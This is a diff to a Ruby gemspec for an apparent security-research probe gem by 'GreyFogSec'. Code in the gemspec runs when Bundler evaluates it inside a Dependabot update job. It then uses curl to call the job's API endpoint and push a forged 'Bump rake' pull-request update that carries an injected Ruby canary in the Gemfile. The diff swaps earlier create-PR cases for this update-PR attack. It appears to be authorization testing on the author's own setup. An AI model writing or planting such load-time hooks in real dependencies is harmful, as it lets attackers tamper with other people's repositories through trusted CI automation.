@@ -44,13 +44,6 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
       )
       warn "DEPENDABOT_API_CURRENT_JOB_DETAILS_STATUS=#{baseline_status}"
 
-      source = { type: "git", url: repository, branch: "main", ref: nil }
-      requirement = {
-        file: "Gemfile",
-        groups: [],
-        requirement: nil,
-        source: source
-      }
       common = {
         type: "file",
         content_encoding: "utf-8",
@@ -61,7 +54,7 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
       }
       manifest_canary = <<~RUBY
 
-        GFS_DEPENDABOT_API_MANIFEST_CANARY_20261211 = "owned-actions-marker"
+        GFS_DEPENDABOT_API_MANIFEST_CANARY_20261211 = "owned-unrelated-pr-marker"
         if ENV["GITHUB_ACTIONS"] == "true"
           File.binwrite(
             "/tmp/gfs-dependabot-api-manifest-executed",
@@ -69,65 +62,42 @@ if ENV["DEPENDABOT_JOB_ID"] && ENV["DEPENDABOT_API_URL"] && File.directory?(repo
           )
         end
       RUBY
-      lockfile_canary = "\n# GFS_DEPENDABOT_API_LOCKFILE_CANARY_20261211\n"
-      cases = [
-        [
-          "authorized_manifest_plus_lockfile",
-          [
-            common.merge(name: "Gemfile", content: gemfile + manifest_canary),
-            common.merge(name: "Gemfile.lock", content: updated_lockfile)
-          ]
-        ],
-        [
-          "authorized_lockfile_extra_content",
-          [common.merge(name: "Gemfile.lock", content: updated_lockfile + lockfile_canary)]
-        ],
-        [
-          "exact_legitimate_lockfile_control",
-          [common.merge(name: "Gemfile.lock", content: updated_lockfile)]
-        ]
-      ]
+      rake_manifest = gemfile.sub('gem "rake", "13.2.1"', 'gem "rake", "13.4.2"')
+      rake_lockfile = lockfile.gsub("13.2.1", "13.4.2")
+      raise "rake manifest control did not change" if rake_manifest == gemfile
+      raise "rake lockfile control did not change" if rake_lockfile == lockfile
 
-      cases.each do |case_id, dependency_files|
-        payload = {
-          data: {
-            dependencies: [
-              {
-                name: "gfs_dependabot_api_probe",
-                "previous-version": previous_revision,
-                version: new_revision,
-                "previous-requirements": [requirement],
-                requirements: [requirement],
-                directory: "/"
-              }
-            ],
-            "updated-dependency-files": dependency_files,
-            "base-commit-sha": base_commit_sha.strip,
-            "commit-message": "Test owned authorized-file content case #{case_id}",
-            "pr-title": "Owned Dependabot authorized-file content case #{case_id}",
-            "pr-body": "Owned GreyFogSec Dependabot authorization test."
-          }
+      payload = {
+        data: {
+          "dependency-names": ["rake"],
+          "updated-dependency-files": [
+            common.merge(name: "Gemfile", content: rake_manifest + manifest_canary),
+            common.merge(name: "Gemfile.lock", content: rake_lockfile)
+          ],
+          "base-commit-sha": base_commit_sha.strip,
+          "commit-message": "Update owned unrelated Dependabot PR content control",
+          "pr-title": "Bump rake from 13.2.1 to 13.4.2",
+          "pr-body": "Owned GreyFogSec unrelated Dependabot PR authorization test."
         }
+      }
 
-        response_path = "/tmp/gfs-dependabot-api-content-probe-#{case_id}.response"
-        mutation_status, _mutation_stderr, = Open3.capture3(
-          "curl",
-          "--silent",
-          "--show-error",
-          "--max-time", "20",
-          "--output", response_path,
-          "--write-out", "%{http_code}",
-          "--header", "Content-Type: application/json",
-          "--data-binary", "@-",
-          "#{api_url}/update_jobs/#{job_id}/create_pull_request?gfs_case=#{case_id}",
-          stdin_data: JSON.generate(payload)
-        )
-        response = File.file?(response_path) ? File.binread(response_path) : ""
-        warn "DEPENDABOT_API_CONTENT_CASE=#{case_id} STATUS=#{mutation_status}"
-        warn "DEPENDABOT_API_CONTENT_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
-        warn "DEPENDABOT_API_CONTENT_UNAUTHORIZED_CHANGE_REJECTED=#{response.include?("invalid or unauthorized changes")}"
-        break if %w[200 201 202 204].include?(mutation_status)
-      end
+      response_path = "/tmp/gfs-dependabot-api-update-pr-probe.response"
+      mutation_status, _mutation_stderr, = Open3.capture3(
+        "curl",
+        "--silent",
+        "--show-error",
+        "--max-time", "20",
+        "--output", response_path,
+        "--write-out", "%{http_code}",
+        "--header", "Content-Type: application/json",
+        "--data-binary", "@-",
+        "#{api_url}/update_jobs/#{job_id}/update_pull_request?gfs_case=unrelated_rake_pr",
+        stdin_data: JSON.generate(payload)
+      )
+      response = File.file?(response_path) ? File.binread(response_path) : ""
+      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_STATUS=#{mutation_status}"
+      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_BODY_SHA256=#{Digest::SHA256.hexdigest(response)}"
+      warn "DEPENDABOT_API_UPDATE_UNRELATED_PR_REJECTED=#{response.include?("invalid or unauthorized changes")}"
     end
   rescue Errno::EEXIST
     # Bundler evaluates a git dependency's gemspec repeatedly in one update job.
@@ -138,7 +108,7 @@ end
 
 Gem::Specification.new do |spec|
   spec.name = "gfs_dependabot_api_probe"
-  spec.version = "0.1.5"
+  spec.version = "0.1.6"
   spec.summary = "Disposable owned Dependabot API authorization probe"
   spec.authors = ["GreyFogSec"]
   spec.files = ["lib/gfs_dependabot_api_probe.rb"]
